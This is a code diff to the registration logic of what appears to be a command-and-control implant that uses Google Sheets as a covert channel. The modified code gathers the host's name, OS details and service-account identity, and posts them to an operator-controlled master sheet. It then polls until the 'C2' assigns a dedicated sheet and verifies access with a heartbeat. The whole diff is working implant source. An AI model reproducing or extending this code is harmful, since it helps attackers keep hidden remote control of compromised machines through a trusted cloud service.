@@ -9,9 +9,8 @@ import socket
 from pathlib import Path
 
 import sys
-_project_root = str(Path(__file__).parent.parent)
-if _project_root not in sys.path:
-    sys.path.insert(0, _project_root)
+# Setup project imports
+from common import import_helper
 
 from common.config import MASTER_SHEET_ID, AGENT_CREDENTIALS, AGENT_STATE_FILE
 from common.utils import generate_agent_id, get_timestamp
@@ -71,6 +70,14 @@ class AgentRegistration:
         """
         Register agent with master sheet
         Returns: (agent_id, sheet_id)
+
+        New Flow (Hybrid OAuth/SA):
+        1. Agent requests registration in master sheet
+        2. C2 sees request → creates sheet (OAuth)
+        3. C2 shares sheet with agent's SA
+        4. C2 writes sheet_id to master
+        5. Agent polls until sheet_id appears
+        6. Agent saves state and starts using sheet
         """
         # Check if already registered
         if self.load_state():
@@ -82,27 +89,73 @@ class AgentRegistration:
             # Generate unique agent ID
             self.agent_id = generate_agent_id()
 
-            # Create dedicated agent sheet
+            # Get our service account email for sheet sharing
+            from common.utils import get_service_account_email
+            sa_email = get_service_account_email(AGENT_CREDENTIALS)
+
+            print(f"[*] Agent ID: {self.agent_id[:8]}...")
+            print(f"[*] SA Email: {sa_email}")
+
+            # Request registration from C2 (write to master sheet)
             master_manager = MasterSheetManager(AGENT_CREDENTIALS, MASTER_SHEET_ID)
-            sheet_title = f"Agent_{self.agent_id[:8]}"
-            self.sheet_id = master_manager.create_sheet(sheet_title)
 
-            print(f"[+] Created dedicated sheet: {self.sheet_id}")
-
-            # Initialize agent sheet with tabs
-            agent_manager = AgentSheetManager(AGENT_CREDENTIALS, self.sheet_id)
-            agent_manager.initialize_agent_sheet()
-
-            # Register in master sheet
             hostname, os_info = self.get_system_info()
             timestamp = get_timestamp()
+
+            print("[*] Requesting sheet from C2...")
             master_manager.register_agent(
                 self.agent_id,
-                self.sheet_id,
+                sa_email,      # C2 will use this to share the sheet
+                None,          # sheet_id = None (pending)
                 hostname,
                 os_info,
-                timestamp
+                timestamp,
+                timestamp,
+                'pending'      # Status: pending → C2 will change to 'registered'
             )
+
+            print("[+] Registration request sent to master sheet")
+            print("[*] Waiting for C2 to assign a sheet...")
+
+            # Poll master sheet until C2 assigns a sheet_id
+            import time
+            max_wait = 300  # 5 minutes
+            poll_interval = 5
+            elapsed = 0
+
+            while elapsed < max_wait:
+                time.sleep(poll_interval)
+                elapsed += poll_interval
+
+                # Check if sheet_id has been assigned
+                self.sheet_id = master_manager.get_agent_sheet_id(self.agent_id)
+
+                if self.sheet_id:
+                    print(f"[+] C2 assigned sheet: {self.sheet_id}")
+                    break
+
+                if elapsed % 15 == 0:  # Progress update every 15s
+                    print(f"[*] Still waiting... ({elapsed}s / {max_wait}s)")
+
+            if not self.sheet_id:
+                raise TimeoutError(
+                    f"C2 did not assign a sheet after {max_wait}s. "
+                    "Check if C2 server is running and monitoring registrations."
+                )
+
+            # Verify we can access the assigned sheet
+            print("[*] Verifying sheet access...")
+            agent_manager = AgentSheetManager(AGENT_CREDENTIALS, self.sheet_id)
+
+            # Try to access it (this will fail if not shared properly)
+            try:
+                agent_manager.send_heartbeat()
+                print("[+] Sheet access verified!")
+            except Exception as e:
+                raise PermissionError(
+                    f"Sheet {self.sheet_id} was assigned but not accessible. "
+                    f"C2 may not have shared it properly. Error: {e}"
+                )
 
             # Save state
             self.registered = True
